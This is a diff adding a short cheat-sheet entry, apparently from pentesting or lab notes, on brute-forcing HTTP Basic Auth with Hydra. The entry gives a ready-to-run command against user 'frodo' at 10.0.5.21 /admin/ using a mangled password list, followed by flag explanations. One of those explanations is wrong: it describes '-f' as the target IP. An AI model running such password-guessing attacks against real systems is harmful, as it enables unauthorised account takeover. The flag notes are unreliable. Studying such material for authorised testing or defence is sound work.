@@ -71,3 +71,14 @@ For HTML POST Forms:
 
 
 
+For HTTP BasicAuth:
+
+```hydra -l frodo -P frodo_mangled.txt -s 80 -f 10.0.5.21 http-get /admin/```
+
+```-s``` : Target port
+
+```-f``` : Target IP
+
+```http-get``` : Module used for HTTP Basic Auth
+
+```/admin/``` : Page you're trying to access
